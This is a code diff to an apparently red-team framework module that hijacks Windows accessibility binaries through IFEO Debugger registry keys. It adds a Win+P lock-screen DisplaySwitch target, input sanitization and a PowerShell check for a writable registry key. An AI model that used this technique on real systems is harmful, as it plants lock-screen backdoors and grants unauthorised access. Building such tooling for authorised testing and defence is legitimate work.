@@ -43,6 +43,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import get_reg_value, sanitize_command_arg
 
 _IFEO_BASE_KEY = (
     r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion"
@@ -70,6 +71,10 @@ _ACCESSIBILITY_TARGETS = {
     "osk": {
         "binary": "osk.exe",
         "description": "On-Screen Keyboard",
+    },
+    "displayswitch": {
+        "binary": "DisplaySwitch.exe",
+        "description": "Display Switch (Win+P at lock screen)",
     },
 }
 
@@ -225,6 +230,24 @@ class IFEOInjection(BaseModule):
             payload_path = self.get_option("PAYLOAD_PATH")
             command = self.get_option("COMMAND")
 
+            # Sanitize user-supplied inputs to prevent command injection
+            if payload_path:
+                try:
+                    payload_path = sanitize_command_arg(payload_path)
+                except ValueError as exc:
+                    return ModuleResult.failure(
+                        error=f"Invalid PAYLOAD_PATH value: {exc}",
+                        output="\n".join(output_lines),
+                    )
+            if command:
+                try:
+                    command = sanitize_command_arg(command)
+                except ValueError as exc:
+                    return ModuleResult.failure(
+                        error=f"Invalid COMMAND value: {exc}",
+                        output="\n".join(output_lines),
+                    )
+
             target_info = _ACCESSIBILITY_TARGETS.get(target_name)
             if not target_info:
                 return ModuleResult.failure(
@@ -350,6 +373,10 @@ class IFEOInjection(BaseModule):
                     output_lines.append(
                         "  Launch On-Screen Keyboard from Ease of Access menu"
                     )
+                case "displayswitch":
+                    output_lines.append(
+                        "  Press Win+P at the lock screen"
+                    )
                 case _:
                     output_lines.append(
                         f"  Launch {binary_name} to trigger the payload"
@@ -428,9 +455,38 @@ class IFEOInjection(BaseModule):
     ) -> bool:
         """Check if the IFEO registry key is writable by the current user.
 
-        Attempts to create the key (if it does not exist) and write a test
-        value, then cleans up.
+        Uses a PowerShell ACL query first for a non-destructive check, then
+        falls back to a test-write approach if PowerShell is unavailable.
         """
+        # Convert HKLM short form to full registry path for PowerShell
+        ps_key = ifeo_key.replace(
+            r"HKLM\SOFTWARE",
+            "HKEY_LOCAL_MACHINE\\SOFTWARE",
+        )
+        ps_cmd = (
+            f'powershell -NoProfile -Command "'
+            f"try {{ "
+            f"$acl = Get-Acl 'Registry::{ps_key}';"
+            f"$user = [System.Security.Principal.WindowsIdentity]::GetCurrent().Name;"
+            f"$rules = $acl.Access | Where-Object {{ "
+            f"($_.IdentityReference -like '*Users*' -or "
+            f"$_.IdentityReference -like '*Everyone*' -or "
+            f"$_.IdentityReference -like '*Authenticated*' -or "
+            f"$_.IdentityReference -eq $user) -and "
+            f"($_.RegistryRights -band "
+            f"[System.Security.AccessControl.RegistryRights]::SetValue) }};"
+            f'if ($rules) {{ Write-Output "WRITABLE" }} '
+            f'else {{ Write-Output "NOT_WRITABLE" }}'
+            f" }} catch {{ Write-Output 'ERROR' }}"
+            f'"'
+        )
+        stdout, _, rc = await self._exec(session, ps_cmd)
+        if rc == 0 and "WRITABLE" in stdout:
+            return True
+        if rc == 0 and "NOT_WRITABLE" in stdout:
+            return False
+
+        # Fallback: test-write approach
         # First try to query the key to see if it exists
         await self._exec(
             session, f'reg query "{ifeo_key}" 2>nul'
@@ -458,6 +514,9 @@ class IFEOInjection(BaseModule):
     ) -> str:
         """Read the current Debugger value from an IFEO key.
 
+        Uses the locale-aware ``get_reg_value`` helper to parse the
+        ``reg query`` output correctly across non-English Windows.
+
         Returns the value string, or empty string if not set.
         """
         stdout, _, rc = await self._exec(
@@ -466,10 +525,4 @@ class IFEOInjection(BaseModule):
         if rc != 0 or not stdout:
             return ""
 
-        for line in stdout.splitlines():
-            line = line.strip()
-            if "debugger" in line.lower():
-                parts = re.split(r"\s{2,}", line, maxsplit=2)
-                if len(parts) >= 3:
-                    return parts[2].strip()
-        return ""
+        return get_reg_value(stdout, "Debugger") or ""
